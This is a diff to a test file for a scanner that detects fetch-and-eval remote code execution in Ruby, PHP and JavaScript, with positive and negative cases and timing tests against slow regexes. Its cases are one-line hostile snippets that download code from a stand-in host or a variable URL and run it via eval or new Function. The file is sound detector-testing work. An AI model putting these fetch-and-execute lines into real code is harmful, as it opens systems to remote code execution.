@@ -16,7 +16,29 @@ _CASES = {
         ("run.rb", "ruby", "eval(Net::HTTP.get(URI('https://payload.example/x')))"),
         ("run.rb", "ruby", "eval URI.open('https://payload.example/x').read"),
         ("run.php", "php", "eval(file_get_contents('https://payload.example/x'));"),
-        ("run.php", "php", "eval(curl_exec($ch));"),
+        (
+            "run.php",
+            "php",
+            "curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);\neval(curl_exec($ch));",
+        ),
+        (
+            "run.php",
+            "php",
+            "curl_setopt_array($ch, [CURLOPT_URL => $u, CURLOPT_RETURNTRANSFER => 1]);\n"
+            "eval(curl_exec($ch));",
+        ),
+        (
+            "run.php",
+            "php",
+            "curl_setopt($ch, CURLOPT_RETURNTRANSFER, 1);\neval( curl_exec ($ch) );",
+        ),
+        ("run.js", "javascript", "eval(await fetch(u).then(r => r.text()))"),
+        ("run.js", "javascript", "eval(await fetch(u).then(function (r) { return r.text(); }))"),
+        ("run.js", "javascript", "eval(await fetch(u, {headers: {a: f()}}).then(r => r.text()))"),
+        ("run.js", "javascript", "eval((await (await fetch(u)).text()))"),
+        ("run.js", "javascript", "eval(\n  await (\n    await fetch(u)\n  ).text()\n)"),
+        ("run.js", "javascript", "new Function(await (await fetch(u)).text())()"),
+        ("run.js", "javascript", "new Function(await fetch(u).then(r => r.text()))()"),
         ("run.rb", "ruby", "eval(Net::HTTP.get_response(URI('https://payload.example/x')).body)"),
         ("run.rb", "ruby", "eval Net::HTTP.get_response(URI(url), {'a' => (1)}).body"),
         ("run.rb", "ruby", "eval(Net::HTTP.get_response(URI(url)).read_body)"),
@@ -27,6 +49,31 @@ _CASES = {
         ("run.rb", "ruby", "eval(URI.parse('https://payload.example/x').read)"),
     ],
     "negative": [
+        ("run.js", "javascript", "eval(await fetch('https://payload.example/x'))"),
+        ("run.js", "javascript", "eval(fetch('https://payload.example/x'))"),
+        ("run.js", "javascript", "eval(await fetch(u).then(r => r.json()))"),
+        ("run.js", "javascript", "eval(await (await fetch(u)).json())"),
+        ("run.js", "javascript", "eval(await (await fetch(u)).arrayBuffer())"),
+        ("run.js", "javascript", "eval(await (await fetch(u)).blob())"),
+        ("run.js", "javascript", "eval(await fetch(u)); const t = await r.text()"),
+        ("run.js", "javascript", "eval(await fetch(u)); console.log(x.text())"),
+        ("run.js", "javascript", "eval(await fetch(u).then(r => r.status))"),
+        ("run.js", "javascript", "new Function(await fetch(u))()"),
+        ("run.js", "javascript", "new Function(fetch(u))()"),
+        ("run.js", "javascript", "new Function('a', 'return 1')"),
+        ("run.php", "php", "eval(curl_exec($ch));"),
+        (
+            "run.php",
+            "php",
+            "curl_setopt($ch, CURLOPT_RETURNTRANSFER, false);\neval(curl_exec($ch));",
+        ),
+        (
+            "run.php",
+            "php",
+            "curl_setopt_array($ch, [CURLOPT_RETURNTRANSFER => 0]);\neval(curl_exec($ch));",
+        ),
+        ("run.php", "php", "// CURLOPT_RETURNTRANSFER\n$ok = curl_exec($ch);"),
+        ("run.php", "php", "curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);\n$r = curl_exec($ch);"),
         ("run.py", "python", "page = requests.get('https://payload.example/x').text"),
         ("run.py", "python", "print(requests.get('https://payload.example/x').text)"),
         ("run.py", "python", "data = eval(open('local.txt').read())"),
@@ -81,3 +128,21 @@ def test_ruby_remote_eval_patterns_stay_fast() -> None:
         started = time.perf_counter()
         _count(line, "run.rb", "ruby")
         assert time.perf_counter() - started < 2.0
+
+
+def test_js_and_php_remote_eval_patterns_stay_fast() -> None:
+    import time
+
+    for text, name, kind in (
+        ("eval(await fetch(" + "(" * 20000, "run.js", "javascript"),
+        ("eval(await fetch(u).then(" + "a(" * 20000, "run.js", "javascript"),
+        ("eval(await fetch(u).then(r => r" + ".x()" * 20000, "run.js", "javascript"),
+        ("eval(await (await fetch(u)" + ")" * 20000, "run.js", "javascript"),
+        ("eval(await fetch(u).then(x))" * 3000, "run.js", "javascript"),
+        ("new Function(" + "a(" * 20000, "run.js", "javascript"),
+        ("CURLOPT_RETURNTRANSFER " * 20000 + "eval(curl_exec(", "run.php", "php"),
+        ("eval(curl_exec(" * 20000, "run.php", "php"),
+    ):
+        started = time.perf_counter()
+        _count(text, name, kind)
+        assert time.perf_counter() - started < 3.0
